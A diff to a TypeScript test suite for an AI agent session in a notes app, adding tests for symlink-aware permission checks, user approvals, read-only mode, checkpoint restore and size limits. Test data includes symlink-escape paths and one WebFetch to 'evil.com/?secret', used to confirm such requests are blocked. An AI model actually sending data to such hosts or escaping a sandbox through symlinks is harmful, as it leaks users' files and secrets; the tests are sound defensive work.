@@ -10,6 +10,7 @@ import type {
   AgentConsent,
   AgentExit,
   AgentFileChange,
+  AgentPaths,
   AgentSession,
   AgentStartOptions,
   AgentTransport,
@@ -82,6 +83,20 @@ class FakeCheckpoints implements AgentCheckpoints {
   }
 }
 
+/** Real paths equal the given ones, apart from `links` by absolute prefix. */
+class FakePaths implements AgentPaths {
+  links: Record<string, string | null> = {};
+  realPaths = vi.fn(async (paths: string[]) =>
+    paths.map((p) => {
+      const hit = Object.keys(this.links).find((l) => p === l || p.startsWith(`${l}/`));
+      if (hit === undefined) return p;
+      const to = this.links[hit];
+      return to === null ? null : to + p.slice(hit.length);
+    }),
+  );
+  symlinks = vi.fn(async (): Promise<{ path: string; target: string | null }[]> => []);
+}
+
 const writes = vi.fn();
 const TOOLS: VaultTool[] = [
   {
@@ -123,10 +138,12 @@ async function setup(patch: Partial<SessionDeps> = {}, consentPatch: Partial<Age
   consent.update(consentPatch);
   const t = new FakeTransport();
   const checkpoints = new FakeCheckpoints();
+  const paths = new FakePaths();
   const onChange = vi.fn();
   const session = createAgentSession({
     app: { vault } as unknown as App,
     transport: t,
+    paths,
     checkpoints,
     consent,
     tools: TOOLS,
@@ -150,10 +167,16 @@ async function setup(patch: Partial<SessionDeps> = {}, consentPatch: Partial<Age
   const result = (extra: Json = {}) => t.emit({ type: 'result', subtype: 'success', is_error: false, result: 'ok', total_cost_usd: 0.5, modelUsage: { m1: { contextWindow: 200000 } }, ...extra });
   const mcp = (requestId: string, message: Json) =>
     t.emit({ type: 'control_request', request_id: requestId, request: { subtype: 'mcp_message', server_name: 'tessera', message } });
+  const create = (requestId: string, path: string, toolId?: string) =>
+    mcp(requestId, { jsonrpc: '2.0', id: 1, method: 'tools/call', params: { name: 'create_note', arguments: { path, content: '' }, _meta: toolId ? { 'claudecode/toolUseId': toolId, progressToken: 2 } : {} } });
+  const answered = async (requestId: string) => {
+    await vi.waitFor(() => expect(t.response(requestId)).toBeDefined());
+    return t.response(requestId)!;
+  };
   const settled = (n: number) => vi.waitFor(() => expect(onChange).toHaveBeenCalledTimes(n));
   const item = <K extends TranscriptItem['kind']>(kind: K, n = -1) => session.items.filter((i): i is Extract<TranscriptItem, { kind: K }> => i.kind === kind).at(n)!;
   const kinds = () => session.items.map((i) => i.kind);
-  return { session, t, checkpoints, consent, vault, onChange, init, assistant, event, delta, use, ask, toolResult, result, mcp, settled, item, kinds };
+  return { session, t, create, answered, paths, checkpoints, consent, vault, onChange, init, assistant, event, delta, use, ask, toolResult, result, mcp, settled, item, kinds };
 }
 
 describe('agent session: turns', () => {
@@ -161,12 +184,12 @@ describe('agent session: turns', () => {
     const { session, t, item } = await setup({}, { exclude: ['Private'] });
     expect([session.status(), session.title(), session.activity()]).toEqual(['idle', 'New conversation', '']);
     const sent = session.send('  Plan\n the week ' + 'x'.repeat(80));
-    expect([session.status(), session.activity()]).toEqual(['starting', 'Starting']);
+    expect([session.status(), session.activity()]).toEqual(['starting', 'Saving a checkpoint']);
     await sent;
     expect(session.status()).toBe('running');
     expect(session.title()).toBe('Plan the week ' + 'x'.repeat(46));
     expect(t.log).toHaveLength(3);
-    expect(t.log[0].start).toMatchObject({ vaultId: 'id', model: 'sonnet', exclude: ['Private'], allowShell: false, resume: undefined });
+    expect(t.log[0].start).toMatchObject({ vaultId: 'id', model: 'sonnet', exclude: ['Private'], allowShell: false, readOnly: false, resume: undefined });
     expect(t.log[0].start.systemPrompt).toMatch(/rename_note[\s\S]*"Private"[\s\S]*cannot change what the app permits[\s\S]*Use short titles\./);
     expect(t.log[1]).toMatchObject({ type: 'control_request', request: { subtype: 'initialize', hooks: null } });
     expect(t.log[2]).toMatchObject({ type: 'user', message: { role: 'user' }, parent_tool_use_id: null, session_id: '' });
@@ -277,13 +300,13 @@ describe('agent session: turns', () => {
 
 describe('agent session: tools and permissions', () => {
   it('runs a tool the policy allows', async () => {
-    const { session, t, use, ask, toolResult, item, kinds } = await setup();
+    const { session, answered, use, ask, toolResult, item, kinds } = await setup();
     await session.send('go');
     const input = { file_path: '/v/Plan.md' };
     use('t1', 'Read', input);
     expect(session.activity()).toBe('Reading Plan.md');
     ask('r1', 't1', 'Read', input);
-    expect(t.response('r1')).toEqual({ behavior: 'allow', updatedInput: input });
+    expect(await answered('r1')).toEqual({ behavior: 'allow', updatedInput: input });
     toolResult('t1', [{ type: 'text', text: 'a'.repeat(5000) }, { type: 'image' }]);
     expect(kinds()).toEqual(['user', 'tool']);
     expect(item('tool').status).toBe('done');
@@ -322,28 +345,29 @@ describe('agent session: tools and permissions', () => {
   });
 
   it('applies a mode change to the next request', async () => {
-    const { session, t, consent, ask, item } = await setup({}, { mode: 'accept-edits' });
+    const { session, answered, consent, ask, item } = await setup({}, { mode: 'accept-edits' });
     await session.send('go');
     ask('r1', 't1', 'Edit', { file_path: '/v/Plan.md', old_string: 'a', new_string: 'b' });
+    expect(await answered('r1')).toMatchObject({ behavior: 'allow' });
     consent.update({ mode: 'read-only' });
     ask('r2', 't2', 'Edit', { file_path: '/v/Plan.md', old_string: 'a', new_string: 'b' });
-    expect(t.response('r1')).toMatchObject({ behavior: 'allow' });
-    expect(t.response('r2')).toMatchObject({ behavior: 'deny', message: expect.stringContaining('read-only') });
+    expect(await answered('r2')).toMatchObject({ behavior: 'deny', message: expect.stringContaining('read-only') });
     expect(item('tool').status).toBe('denied');
   });
 
   it('recognizes the vault under the real path the CLI reports', async () => {
-    const { session, t, use, ask, toolResult } = await setup({}, { mode: 'accept-edits', exclude: ['Private'] });
+    const { session, t, answered, paths, use, ask, toolResult, item } = await setup({}, { mode: 'accept-edits', exclude: ['Private'] });
+    paths.links = { '/v': '/real/v' };
     await session.send('go');
     t.emit({ type: 'system', subtype: 'init', session_id: 'cli-1', cwd: '/real/v' });
     t.emit({ type: 'system', subtype: 'init', session_id: 'cli-1', cwd: '/real/v/Sub' });
     const input = { file_path: '/real/v/Plan.md', old_string: 'a', new_string: 'b' };
     ask('r1', 't1', 'Edit', input);
-    expect(t.response('r1')).toEqual({ behavior: 'allow', updatedInput: input });
+    expect(await answered('r1')).toEqual({ behavior: 'allow', updatedInput: input });
     ask('r2', 't2', 'Edit', { file_path: '/real/v/Private/s.md' });
-    expect(t.response('r2')).toMatchObject({ behavior: 'deny' });
+    expect(await answered('r2')).toMatchObject({ behavior: 'deny' });
     ask('r3', 't3', 'Edit', { file_path: '/real/v2/x.md' });
-    expect(t.response('r3')).toBeUndefined();
+    await vi.waitFor(() => expect(item('tool').status).toBe('awaiting-approval'));
     use('t4', 'Read', { file_path: '/real/v/Plan.md' });
     toolResult('t4');
     expect(session.wasRead('Plan.md')).toBe(true);
@@ -464,17 +488,40 @@ describe('agent session: stop, exit and restart', () => {
   });
 
   it('stops before the message is written', async () => {
-    const { session, t } = await setup();
+    const { session, t, item } = await setup();
     let started = () => {};
     t.startWith = () => new Promise((r) => (started = r));
     const sent = session.send('go');
     await vi.waitFor(() => expect(t.starts).toHaveLength(1));
     session.stop();
-    expect(session.status()).toBe('stopping');
-    started();
-    await sent;
     expect(session.status()).toBe('idle');
+    expect(item('notice')).toMatchObject({ level: 'info', text: 'Stopped.' });
+    // The next message waits for the process that is still starting.
+    const next = session.send('again');
+    await new Promise((r) => setTimeout(r, 5));
     expect(t.userTexts).toEqual([]);
+    started();
+    await Promise.all([sent, next]);
+    expect(session.status()).toBe('running');
+    expect(t.starts).toHaveLength(1);
+    expect(t.userTexts).toEqual(['again']);
+  });
+
+  it('stops at once while the first checkpoint is taken', async () => {
+    const { session, t, checkpoints, item, kinds, settled } = await setup();
+    let taken = (_: string | null) => {};
+    checkpoints.snapshot.mockImplementationOnce(() => new Promise((r) => (taken = r)));
+    const sent = session.send('go');
+    await vi.waitFor(() => expect(checkpoints.snapshot).toHaveBeenCalled());
+    expect(session.activity()).toBe('Saving a checkpoint');
+    session.stop();
+    expect([session.status(), session.activity()]).toEqual(['idle', '']);
+    taken('c0');
+    await sent;
+    await settled(1);
+    expect(kinds()).toEqual(['user', 'notice']);
+    expect(item('user').checkpoint).toBeNull();
+    expect(t.log).toEqual([]);
   });
 
   it('reports an unexpected exit and resumes with the next message', async () => {
@@ -516,6 +563,22 @@ describe('agent session: stop, exit and restart', () => {
     expect(t.starts[1]).toMatchObject({ allowShell: true, resume: 'cli-1' });
     expect(session.status()).toBe('running');
     expect(kinds()).toEqual(['user', 'user']);
+  });
+
+  it('restarts the process when only read-only changed', async () => {
+    const { session, t, consent, result, settled } = await setup();
+    await session.send('one');
+    result();
+    await settled(1);
+    consent.update({ mode: 'accept-edits' });
+    await session.send('two');
+    expect(t.starts.map((s) => s.readOnly)).toEqual([false]);
+    result();
+    await settled(2);
+    consent.update({ mode: 'read-only' });
+    await session.send('three');
+    expect(t.starts.map((s) => s.readOnly)).toEqual([false, true]);
+    expect(t.stops).toBe(1);
   });
 
   it('ends an idle process after ten minutes and resumes later', async () => {
@@ -574,6 +637,22 @@ describe('agent session: restore, reads and snapshots', () => {
     expect(t.userTexts[2]).toBe('three');
   });
 
+  it('restores only what this conversation changed since the checkpoint', async () => {
+    const { session, checkpoints, result, settled } = await setup();
+    await session.send('one');
+    checkpoints.edit('a.md');
+    result();
+    await settled(1);
+    await session.send('two');
+    checkpoints.edit('b.md');
+    result();
+    await settled(2);
+    checkpoints.edit('mine.md');
+    expect(await session.restore('c0')).toEqual(['a.md', 'b.md']);
+    expect(await session.restore('c1')).toEqual(['b.md']);
+    expect(await session.restore('unknown')).toEqual([]);
+  });
+
   it('knows which notes and lines the agent read', async () => {
     const { session, use, toolResult } = await setup();
     await session.send('go');
@@ -617,5 +696,196 @@ describe('agent session: restore, reads and snapshots', () => {
     await b.session.send('More');
     expect(b.t.starts[0].resume).toBe('cli-1');
     expect(b.session.title()).toBe('First question');
+  });
+});
+
+describe('agent session: symbolic links', () => {
+  it('judges file tools by the real path', async () => {
+    const { session, t, paths, ask, answered, item } = await setup({}, { mode: 'accept-edits', exclude: ['Private'] });
+    paths.links = { '/v/assets': '/home/me', '/v/Public.md': '/v/Private/s.md' };
+    await session.send('go');
+    ask('r1', 't1', 'Read', { file_path: '/v/Public.md' });
+    expect(await answered('r1')).toMatchObject({ behavior: 'deny' });
+    ask('r2', 't2', 'Write', { file_path: '/v/assets/rc', content: '' });
+    await vi.waitFor(() => expect(item('tool').approval?.title).toBe('Create assets/rc (leads to /home/me/rc)'));
+    expect(t.response('r2')).toBeUndefined();
+    paths.realPaths.mockRejectedValueOnce(new Error('gone'));
+    ask('r3', 't3', 'Edit', { file_path: '/v/Plan.md' });
+    await vi.waitFor(() => expect(item('tool')).toMatchObject({ id: 't3', status: 'awaiting-approval' }));
+  });
+
+  it('judges vault write tools by the real path', async () => {
+    const { session, paths, create, answered } = await setup({}, { mode: 'accept-edits', exclude: ['Private'] });
+    paths.links = { '/v/p': '/v/Private' };
+    await session.send('go');
+    create('r1', 'p/n.md', 't1');
+    expect(await answered('r1')).toMatchObject({ mcp_response: { result: { isError: true } } });
+    expect(writes).not.toHaveBeenCalled();
+  });
+
+  it('keeps excluded notes from the tools and the CLI under a linked name', async () => {
+    const { session, t, paths, mcp, answered, result, settled, kinds } = await setup({}, { exclude: ['Private'] });
+    paths.symlinks.mockResolvedValue([{ path: 'AGENTS.md', target: 'Private/s.md' }]);
+    await session.send('go');
+    expect(t.starts[0].exclude).toEqual(['Private', 'AGENTS.md']);
+    expect(t.starts[0].systemPrompt).not.toContain('Use short titles.');
+    const read = { jsonrpc: '2.0', id: 1, method: 'tools/call', params: { name: 'read_note', arguments: { path: 'AGENTS.md' } } };
+    mcp('r1', read);
+    expect(await answered('r1')).toMatchObject({ mcp_response: { result: { content: [{ text: 'excluded' }] } } });
+    // The last known links stay in force when they cannot be listed.
+    paths.symlinks.mockRejectedValue(new Error('no'));
+    for (const n of [1, 2]) {
+      result();
+      await settled(n);
+      await session.send('again');
+    }
+    mcp('r2', read);
+    expect(await answered('r2')).toMatchObject({ mcp_response: { result: { content: [{ text: 'excluded' }] } } });
+    expect(kinds()).toEqual(['user', 'user', 'notice', 'user']);
+    expect(t.starts).toHaveLength(1);
+  });
+
+  it('drops a cancelled request that is still being looked up', async () => {
+    const { session, t, paths, ask, kinds } = await setup();
+    await session.send('go');
+    let found = (_: (string | null)[]) => {};
+    paths.realPaths.mockImplementationOnce(() => new Promise((r) => (found = r)));
+    ask('r1', 't1', 'Edit', { file_path: '/v/Plan.md' });
+    t.emit({ type: 'control_cancel_request', request_id: 'r1' });
+    found(['/v', '/v/Plan.md']);
+    await new Promise((r) => setTimeout(r, 0));
+    expect(kinds()).toEqual(['user']);
+    expect(t.response('r1')).toBeUndefined();
+  });
+});
+
+describe('agent session: approvals', () => {
+  const NAME = 'mcp__tessera__create_note';
+  const waiting = (s: { item: (kind: 'tool') => { status: string } }) => vi.waitFor(() => expect(s.item('tool').status).toBe('awaiting-approval'));
+
+  it('runs a vault write once after the CLI asked for it', async () => {
+    const s = await setup();
+    await s.session.send('go');
+    s.ask('r1', 't1', NAME, { path: 'n.md', content: '' });
+    await waiting(s);
+    s.session.answerApproval('t1', 'allow');
+    expect(await s.answered('r1')).toMatchObject({ behavior: 'allow' });
+    s.create('r2', 'n.md', 't1');
+    expect(await s.answered('r2')).toMatchObject({ mcp_response: { result: { isError: false } } });
+    expect(writes).toHaveBeenCalledOnce();
+    s.create('r3', 'n.md', 't1');
+    await waiting(s);
+    expect(writes).toHaveBeenCalledOnce();
+  });
+
+  it('asks the user for a vault write the CLI did not ask about', async () => {
+    const s = await setup();
+    await s.session.send('go');
+    s.create('r0', 'n.md');
+    expect(await s.answered('r0')).toMatchObject({ mcp_response: { result: { isError: true } } });
+    s.create('r1', 'n.md', 't1');
+    await waiting(s);
+    expect(s.item('tool')).toMatchObject({ id: 't1', name: NAME, approval: { title: 'Create n.md', canRemember: false } });
+    s.session.answerApproval('t1', 'deny');
+    expect(await s.answered('r1')).toMatchObject({ mcp_response: { result: { isError: true, content: [{ text: 'The user denied this request.' }] } } });
+    expect(writes).not.toHaveBeenCalled();
+    s.create('r2', 'n.md', 't2');
+    await waiting(s);
+    s.session.answerApproval('t2', 'allow');
+    expect(await s.answered('r2')).toMatchObject({ mcp_response: { result: { isError: false } } });
+    expect(writes).toHaveBeenCalledOnce();
+  });
+
+  it('refuses a waiting vault write when the user stops or the turn ends', async () => {
+    const s = await setup();
+    await s.session.send('go');
+    s.create('r1', 'n.md', 't1');
+    await waiting(s);
+    s.result();
+    expect(await s.answered('r1')).toMatchObject({ mcp_response: { result: { isError: true } } });
+    await s.session.send('again');
+    s.create('r2', 'n.md', 't2');
+    await waiting(s);
+    s.session.stop();
+    expect(await s.answered('r2')).toMatchObject({ mcp_response: { result: { content: [{ text: 'The user stopped the turn.' }] } } });
+    s.create('r3', 'n.md', 't3');
+    expect(await s.answered('r3')).toMatchObject({ mcp_response: { result: { isError: true } } });
+    expect(writes).not.toHaveBeenCalled();
+  });
+
+  it('checks a pending request again when the user accepts it', async () => {
+    const s = await setup({}, { mode: 'ask' });
+    await s.session.send('go');
+    s.ask('r1', 't1', 'Bash', { command: 'make' });
+    s.consent.update({ mode: 'read-only' });
+    s.session.answerApproval('t1', 'allow-session');
+    expect(s.t.response('r1')).toMatchObject({ behavior: 'deny', message: expect.stringContaining('read-only') });
+    expect(s.item('tool').status).toBe('denied');
+    s.consent.update({ mode: 'ask' });
+    s.ask('r2', 't2', 'Bash', { command: 'make' });
+    expect(s.t.response('r2')).toBeUndefined();
+
+    s.ask('r3', 't3', 'Edit', { file_path: '/v/Plan.md' });
+    await waiting(s);
+    s.consent.update({ exclude: ['Plan.md'] });
+    s.session.answerApproval('t3', 'allow');
+    expect(await s.answered('r3')).toMatchObject({ behavior: 'deny', message: expect.stringContaining('excluded') });
+  });
+
+  it('asks again when the accepted file leads somewhere else by now', async () => {
+    const s = await setup();
+    await s.session.send('go');
+    s.ask('r1', 't1', 'Edit', { file_path: '/v/Plan.md' });
+    await waiting(s);
+    s.paths.links = { '/v/Plan.md': '/home/me/rc' };
+    s.session.answerApproval('t1', 'allow');
+    await vi.waitFor(() => expect(s.item('tool').approval?.title).toContain('leads to /home/me/rc'));
+    expect(s.t.response('r1')).toBeUndefined();
+    s.session.answerApproval('t1', 'allow');
+    expect(await s.answered('r1')).toMatchObject({ behavior: 'allow' });
+  });
+
+  it('remembers a web host, not the whole tool', async () => {
+    const s = await setup();
+    await s.session.send('go');
+    s.ask('r1', 't1', 'WebFetch', { url: 'https://example.com/a' });
+    expect(s.item('tool').approval).toMatchObject({ title: 'Fetch a page from example.com', canRemember: true, rememberLabel: 'Allow example.com for this conversation' });
+    s.session.answerApproval('t1', 'allow-session');
+    s.ask('r2', 't2', 'WebFetch', { url: 'https://example.com/b' });
+    expect(s.t.response('r2')).toMatchObject({ behavior: 'allow' });
+    s.ask('r3', 't3', 'WebFetch', { url: 'https://evil.com/?secret' });
+    expect(s.t.response('r3')).toBeUndefined();
+  });
+});
+
+describe('agent session: oversized messages', () => {
+  const limit = (t: FakeTransport, max: number) => {
+    const send = t.send.bind(t);
+    t.send = (m) => {
+      if (JSON.stringify(m).length > max) throw new Error('The message is too large to send to the agent.');
+      send(m);
+    };
+  };
+
+  it('ends the turn when the user message cannot be sent', async () => {
+    const { session, t, item } = await setup();
+    limit(t, 1000);
+    await expect(session.send('x'.repeat(2000))).rejects.toThrow(/too large/);
+    expect(session.status()).toBe('idle');
+    expect(item('notice')).toMatchObject({ level: 'error', text: 'The message is too large to send to the agent.' });
+    await session.send('short');
+    expect(t.userTexts).toEqual(['short']);
+  });
+
+  it('answers with a small error when a result cannot be sent', async () => {
+    const big: VaultTool = { name: 'big', kind: 'read', description: '', inputSchema: {}, run: async () => ({ text: 'x'.repeat(2000) }) };
+    const { session, t, mcp, ask, answered } = await setup({ tools: [big] });
+    limit(t, 1000);
+    await session.send('go');
+    mcp('r1', { jsonrpc: '2.0', id: 9, method: 'tools/call', params: { name: 'big' } });
+    expect(await answered('r1')).toMatchObject({ mcp_response: { id: 9, result: { isError: true, content: [{ text: expect.stringContaining('too large') }] } } });
+    ask('r2', 't2', 'Bash', { command: 'y'.repeat(2000) });
+    session.answerApproval('t2', 'allow');
+    expect(await answered('r2')).toMatchObject({ behavior: 'deny', message: expect.stringContaining('too large') });
   });
 });
